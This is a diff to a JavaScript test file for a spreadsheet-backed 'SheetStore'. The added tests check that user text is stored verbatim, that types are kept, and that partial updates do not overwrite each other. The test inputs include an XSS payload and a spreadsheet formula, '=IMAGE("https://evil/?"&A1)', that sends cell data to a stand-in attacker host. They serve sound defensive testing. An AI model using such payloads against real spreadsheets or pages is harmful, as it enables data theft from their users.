@@ -82,9 +82,31 @@ for (const [kind, make] of Object.entries(kinds)) {
   });
 }
 
-test('SheetStore: objects are stored as JSON and read back', () => {
+test('SheetStore: user text is stored verbatim (no JSON decoding, no formula, no coercion)', () => {
   const s = new g.SheetStore(fakeSpreadsheet());
-  s.ensureTable('t', ['id', 'details', 'deleted']);
-  s.insert('t', { id: 'a', details: { x: 1 }, deleted: false });
-  assert.deepEqual(JSON.parse(JSON.stringify(s.select('t')[0].details)), { x: 1 });
+  s.ensureTable('t', ['id', 'name', 'deleted']);
+  const texts = ['{"__html":"<img src=x onerror=alert(1)>"}', '=IMAGE("https://evil/?"&A1)', '+33', '-1', '@x', '0123', "'quoted"];
+  texts.forEach((name, i) => s.insert('t', { id: 'r' + i, name, deleted: false }));
+  assert.deepEqual([...s.select('t').map((r) => r.name)], texts);
+  s.update('t', 'r0', { name: '=1+1' });
+  assert.equal(s.select('t', (r) => r.id === 'r0')[0].name, '=1+1');
+});
+
+test('SheetStore: numbers and booleans keep their type', () => {
+  const s = new g.SheetStore(fakeSpreadsheet());
+  s.ensureTable('t', ['id', 'n', 'deleted']);
+  s.insert('t', { id: 'a', n: 48, deleted: false });
+  assert.equal(s.select('t')[0].n, 48);
+});
+
+test('SheetStore: update writes only patched columns (no lost update between requests)', () => {
+  const ss = fakeSpreadsheet();
+  const a = new g.SheetStore(ss);
+  const b = new g.SheetStore(ss);
+  a.ensureTable('t', ['id', 'state', 'last', 'deleted']);
+  a.insert('t', { id: 'x', state: 'approved', last: '', deleted: false });
+  a.select('t');                       // requête A lit la ligne
+  b.update('t', 'x', { state: 'suspended' }); // requête B suspend
+  a.update('t', 'x', { last: 'now' }); // requête A ne touche que last
+  assert.equal(new g.SheetStore(ss).select('t')[0].state, 'suspended');
 });
